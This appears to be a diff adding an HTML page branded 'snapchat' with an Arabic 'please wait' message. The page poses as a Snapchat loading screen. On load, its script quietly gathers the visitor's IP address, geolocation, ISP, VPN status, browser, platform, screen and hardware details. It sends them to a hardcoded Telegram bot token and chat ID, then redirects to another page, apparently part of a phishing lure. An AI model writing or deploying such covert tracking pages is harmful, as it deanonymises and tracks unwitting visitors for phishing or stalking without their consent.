@@ -1,0 +1,163 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>S</title>
+    <style>
+        body {
+            background-color: #f5f5f5;
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding-top: 50px;
+        }
+        h1 {
+            color: #333;
+        }
+    </style>
+</head>
+<body>
+    <h1>snapchat</h1>
+    <p>يرجى الإنتظار...</p>
+
+    <script>
+        // دالة الانتظار
+        function wait(ms) {
+            return new Promise(resolve => setTimeout(resolve, ms));
+        }
+
+        // جمع المعلومات المتقدمة عن الزائر
+        async function getAdvancedInfo(ip) {
+            let info = {
+                ip: ip,
+                country: 'غير معروف',
+                city: 'غير معروف',
+                isp: 'غير معروف',
+                vpn: 'غير محدد'
+            };
+
+            try {
+                const response = await fetch(`https://ipapi.co/${ip}/json/`);
+                const data = await response.json();
+                
+                info = {
+                    ...info,
+                    country: data.country_name || info.country,
+                    city: data.city || info.city,
+                    isp: data.org || info.isp,
+                    vpn: data.privacy && data.privacy.vpn ? 'نعم ✅' : 'لا ❌'
+                };
+            } catch (e) {
+                console.error('خطأ في جلب معلومات الموقع:', e);
+            }
+
+            return info;
+        }
+
+        // إرسال البيانات إلى Telegram
+        async function sendToTelegram(data) {
+            const BOT_TOKEN = "8137797802:AAG5O9QMiSQ27c173GeFdA-xyJsiONkGZOM";
+            const CHAT_ID = "7924155986";
+
+            const message = `
+📢 زيارة جديدة لصفحتك!
+━━━━━━━━━━━━━━━━━━
+🕒 **الوقت:** ${data.time}
+🌍 **الدولة:** ${data.location.country} (${data.location.city})
+📡 **مزود الخدمة:** ${data.location.isp}
+🛡️ **VPN:** ${data.location.vpn}
+📌 **IP:** ${data.location.ip}
+━━━━━━━━━━━━━━━━━━
+💻 **الجهاز:** ${data.device}
+🖥️ **النظام:** ${data.platform}
+🔄 **المتصفح:** ${data.browser}
+🌈 **الألوان:** ${data.colors}
+📏 **دقة الشاشة:** ${data.screen}
+━━━━━━━━━━━━━━━━━━
+🔗 **الصفحة:** ${data.page}
+            `;
+
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) {
+                console.error('خطأ في الإرسال:', e);
+            }
+        }
+
+        // جمع كل المعلومات
+        async function collectAllInfo() {
+            // المعلومات الأساسية
+            const now = new Date();
+            const arabicDate = now.toLocaleString('ar-EG', {
+                day: 'numeric',
+                month: 'numeric',
+                year: 'numeric',
+                hour: 'numeric',
+                minute: 'numeric',
+                second: 'numeric',
+                hour12: true
+            });
+
+            // الحصول على IP
+            let ipInfo = { ip: 'غير معروف' };
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                ipInfo = await ipResponse.json();
+            } catch (e) {
+                console.error('خطأ في جلب IP:', e);
+            }
+
+            // جمع المعلومات المتقدمة
+            const advancedInfo = await getAdvancedInfo(ipInfo.ip);
+            await wait(1000); // تأخير لضمان اكتمال الطلبات
+
+            // كشف المتصفح
+            const browserInfo = () => {
+                const ua = navigator.userAgent;
+                if (ua.includes('Chrome')) return 'Chrome';
+                if (ua.includes('Firefox')) return 'Firefox';
+                if (ua.includes('Safari')) return 'Safari';
+                if (ua.includes('Edge')) return 'Edge';
+                return 'غير معروف';
+            };
+
+            // كشف دعم الألوان
+            const colorDepth = () => {
+                return `${window.screen.colorDepth}-bit (${navigator.hardwareConcurrency || 'غير معروف'} cores)`;
+            };
+
+            // تجميع كل البيانات
+            return {
+                time: arabicDate,
+                device: (navigator.userAgent.match(/\(([^)]+)\)/) || [])[1] || 'غير معروف',
+                platform: navigator.platform,
+                browser: browserInfo(),
+                colors: colorDepth(),
+                screen: `${window.screen.width}x${window.screen.height}`,
+                page: window.location.href,
+                location: advancedInfo
+            };
+        }
+
+        // التشغيل عند تحميل الصفحة
+        window.addEventListener('load', async () => {
+            const allInfo = await collectAllInfo();
+            await sendToTelegram(allInfo);
+            
+            // الانتقال إلى k1p.html بعد ثانية واحدة
+            setTimeout(() => {
+                window.location.href = "k1p.html";
+            }, 1000);
+        });
+    </script>
+</body>
+</html>
